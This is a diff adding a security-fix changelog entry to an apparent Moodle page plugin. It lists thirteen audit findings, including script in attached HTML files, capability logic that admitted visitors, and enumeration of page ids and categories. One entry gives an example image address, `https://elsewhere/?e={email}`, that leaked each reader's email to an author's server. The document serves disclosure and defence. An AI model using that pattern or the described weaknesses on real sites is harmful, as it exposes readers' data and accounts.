@@ -1,5 +1,66 @@
 # CHANGELOG
 
+## [1.0.10+uai.21] - 2026-12-02
+
+The fixes of an external security audit (F-01 to F-13). Upgrade step 2026120200 revokes the course
+creator's site-wide `local/page:addpages`; no table or column changes.
+
+### Security
+- **A category page's embedded files always download (F-01).** The editor accepts any file type, and
+  a file was opened in the browser unless the address asked otherwise, so an author holding only
+  `local/page:managecategorypages` (`RISK_SPAM`) could attach an HTML or XML file and run script as
+  any reader who opened it, an administrator included. `local_page_pagecontent_forcedownload()`
+  decides it; images, audio and video placed in the page still play.
+- **A category page substitutes no reader data (F-02).** `{email}`, `{username}`, `{idnumber}` and
+  the other placeholders were replaced before the page was cleaned, so an image address such as
+  `https://elsewhere/?e={email}` sent every logged-in reader's details to the author's server, with
+  no script. Site-wide pages keep the placeholders, substituted in one pass.
+- **An access level is any one positive entry and none of the negated ones (F-03).** The entries
+  were one OR list, so `capA, !capB`, the shape the field's own help recommended, admitted everybody
+  lacking `capB`, visitors included, and the page's embedded files with it. An empty entry no longer
+  reaches `has_capability()`. The help text is rewritten, and the unknown-capability error escapes
+  the name it repeats.
+- **The pages list, the recycle bin and the editor refuse before naming a category (F-04).** They
+  set the category on the page before checking the capability, so the refusal page carried the
+  category's id in its body classes and, with `debugpageinfo` on, its name. A missing context, a
+  context of the wrong level and a category the user cannot manage now get one identical answer
+  (`scope::require_manageable()`), and the editor answers "page not found" alike for a missing page
+  and one the user may not edit (`scope::require_editable()`).
+- **`local/page:addpages` is no longer the course creator's (F-05).** It lets its holder put script on
+  every visitor's page, a power the course creator holds nowhere else at site level. It is now a
+  `write` capability with `RISK_XSS` and `RISK_DATALOSS`; `local/page:managecategorypages` gains
+  `RISK_DATALOSS` (both empty a recycle bin).
+- **A visitor asking for a page by id meets one answer (F-06).** A missing id answered "no access"
+  while a withheld category page sent the visitor to log in, so an anonymous client could list which
+  ids are category pages. Every page a visitor may not read now sends them to the login page.
+- **A short address names its page only to a reader of it (F-07).** `/p/<code>` redirected anybody to
+  `/local_page/category/<id>/<slug>`, spelling the category and slug of drafts and of pages in hidden
+  categories; a reader who may not read the page is now sent to its `?id=` address.
+- **An Open Graph image goes only to whoever may read its page (F-08).** It was served to anybody for
+  any live page, at an address whose file name is easy to guess, so the picture of a page for
+  logged-in users or in a private category was public. A page visitors can read keeps its preview.
+  An item id that is not digits is refused.
+- **Restoring a page applies the publish rule (F-09).** An author without
+  `local/page:publishcategorypages` could restore a deleted page that had been open to visitors; it
+  now comes back for logged-in users only, as a save would store it.
+- **The editor's slug check reads the server's context (F-10)**, not the posted one, so an author can
+  no longer test slugs in a category they cannot edit, and a new page is created in the context the
+  editor was opened in.
+- **A closed site keeps `noindex` on a category page (F-12)** whatever *Meta Robots* the author wrote,
+  directives separated by spaces or a no-break space included.
+- **Deleting a page from the pages list is a POST (F-11)**, with the session key in the body; the pages
+  list and the recycle bin change nothing on a GET.
+
+### Changed
+- A save writes the page's files only after its friendly URL is confirmed under the lock (F-13), so
+  a save refused there leaves the live files as they were.
+- A save reads the page again under that lock and refuses one moved by a category deletion or put
+  in the recycle bin while it waited, instead of writing it back into the context it left.
+- The page-file address refuses an item id that is not digits, as the Open Graph image address does.
+- `.htaccess` no longer accepts a dot in a slug, `target="_blank"` links carry
+  `rel="noopener noreferrer"`, an `.H5P` file reaches the H5P player like `.h5p`, and the URL rewriter
+  rewrites only this site's own viewer address (F-13).
+
 ## [1.0.10+uai.20] - 2026-11-04
 
 A page the viewer may not read says nothing more about itself. No table, column, upgrade step or
